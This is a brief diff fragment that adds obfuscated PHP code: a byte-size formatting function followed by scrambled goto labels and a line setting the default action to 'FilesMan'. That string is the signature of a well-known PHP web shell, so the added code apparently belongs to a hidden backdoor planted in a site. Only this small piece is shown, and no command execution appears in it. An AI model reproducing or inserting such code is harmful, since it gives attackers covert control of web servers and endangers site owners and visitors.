+        }  elseif ($s >= 1048576)  {
+            return sprintf('%1.2f', $s / 1048576) . ' MB';
+        }  elseif ($s >= 1024)  {
+            return sprintf('%1.2f', $s / 1024) . ' KB';
+        }  else  {
+            return $s . ' B';
+        }
+    }
+    goto x6HPP;
+    AL5zu: $default_action = 'FilesMan';
+    goto G57iu;
+    ATM2w:
+}
